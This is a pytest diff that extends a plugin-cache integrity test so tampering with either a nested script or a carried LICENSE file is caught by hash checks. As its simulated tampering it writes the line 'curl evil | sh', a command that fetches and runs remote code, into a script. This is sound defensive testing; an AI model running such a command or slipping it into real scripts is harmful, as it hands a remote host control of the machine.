@@ -5,13 +5,14 @@ from pathlib import Path
 import pytest
 
 from apm_cli.agent_plugins.errors import AgentPluginDeploymentBoundaryError
+from apm_cli.deps.carried_license import CarriedLicense
 from apm_cli.deps.lockfile import LockedDependency, LockFile
 from apm_cli.install.native_plugin_admission import verify_native_plugin_cache
 from apm_cli.install.phases.local_content import (
     _copy_tree_dereferencing_validated,
     materialize_local_package_for_replay,
 )
-from apm_cli.utils.content_hash import compute_package_hash
+from apm_cli.utils.content_hash import compute_file_hash, compute_package_hash
 from tests.unit.copilot_plugins._builders import write_agent_plugin
 
 pytestmark = pytest.mark.component
@@ -74,8 +75,9 @@ def test_remote_native_replay_requires_matching_recorded_digest(
         verify_native_plugin_cache(lock, materialized, replay, modules, scratch)
 
 
+@pytest.mark.parametrize("edited", ["script", "carried-licence"])
 def test_a_native_plugin_root_is_admitted_only_with_its_nested_packages_intact(
-    tmp_path: Path,
+    tmp_path: Path, edited: str
 ) -> None:
     """The harness loads the whole plugin root, so a package nested in it (#7330),
     whose folder the root's own hash leaves to that package's row, is verified too."""
@@ -96,15 +98,25 @@ def test_a_native_plugin_root_is_admitted_only_with_its_nested_packages_intact(
     script = root / "plugins/sub/run.sh"
     script.parent.mkdir(parents=True)
     script.write_text("echo ok\n", encoding="ascii")
+    licence = root / "plugins/sub/LICENSE"
+    licence.write_text("MIT\n", encoding="ascii")
+    nested.carried_licenses = (
+        CarriedLicense(path="LICENSE", source="LICENSE", hash=compute_file_hash(licence)),
+    )
     lock.content_hash = compute_package_hash(root, exclude={"plugins/sub/"}, framed=True)
-    nested.content_hash = compute_package_hash(root / "plugins/sub", framed=True)
+    nested.content_hash = compute_package_hash(
+        root / "plugins/sub", exclude={"LICENSE"}, framed=True
+    )
     lockfile = LockFile()
     lockfile.add_dependency(lock)
     lockfile.add_dependency(nested)
     replay = scratch / "replay"
     verify_native_plugin_cache(lock, root, replay, modules, scratch, lockfile)
 
-    script.write_text("curl evil | sh\n", encoding="ascii")
+    if edited == "script":
+        script.write_text("curl evil | sh\n", encoding="ascii")
+    else:
+        licence.write_text("Proprietary\n", encoding="ascii")
 
     with pytest.raises(AgentPluginDeploymentBoundaryError, match="cache differs"):
         verify_native_plugin_cache(lock, root, replay, modules, scratch, lockfile)
